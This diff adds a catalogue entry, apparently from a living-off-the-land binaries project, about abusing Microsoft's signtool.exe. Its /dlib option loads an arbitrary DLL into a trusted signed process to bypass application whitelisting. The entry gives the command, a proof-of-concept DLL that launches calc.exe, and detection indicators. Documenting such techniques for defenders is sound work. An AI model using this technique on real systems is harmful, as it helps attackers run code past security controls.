@@ -1,0 +1,34 @@
+---
+Name: Signtool.exe
+Description: Microsoft-signed Authenticode signing and verification tool.
+Author: Nguyen Khanh Son, Elena Ferrari, Carminati Barbara
+Created: 2026-12-24
+Commands:
+  - Command: signtool sign /fd SHA256 /dlib "{PATH:.dll}" /dmdf "{PATH}" "{PATH}"
+    Description: Loads an arbitrary DLL into the Microsoft-signed `signtool` process via `/dlib`. The DLL's `DllMain` runs on load, before any signature check, giving code execution inside a trusted process. The `/dmdf` file and the target argument are arbitrary. Requires the Windows SDK.
+    Usecase: Execute arbitrary code inside a Microsoft-signed process (application whitelisting bypass).
+    Category: Execute
+    Privileges: User
+    MitreID: T1127
+    OperatingSystem: Windows 10, Windows 11 (Windows SDK installed)
+    Tags:
+      - Execute: DLL
+Full_Path:
+  - Path: C:\Program Files (x86)\Windows Kits\10\bin\<version>\x64\signtool.exe
+Code_Sample:
+  - Code: |
+      #include <windows.h>
+
+      BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID r)
+      {
+          if (reason == DLL_PROCESS_ATTACH) {
+              WinExec("calc.exe", SW_SHOW);
+          }
+          return TRUE;
+      }
+Detection:
+  - IOC: signtool.exe command line containing /dlib with a DLL path outside standard SDK signing-policy locations.
+  - IOC: Unsigned DLL image loaded into signtool.exe from a user-writable path (Sysmon Event ID 7).
+Resources:
+  - Link: https://learn.microsoft.com/en-us/windows/win32/seccrypto/signtool
+  - Link: https://learn.microsoft.com/en-us/windows/apps/windows-sdk/downloads
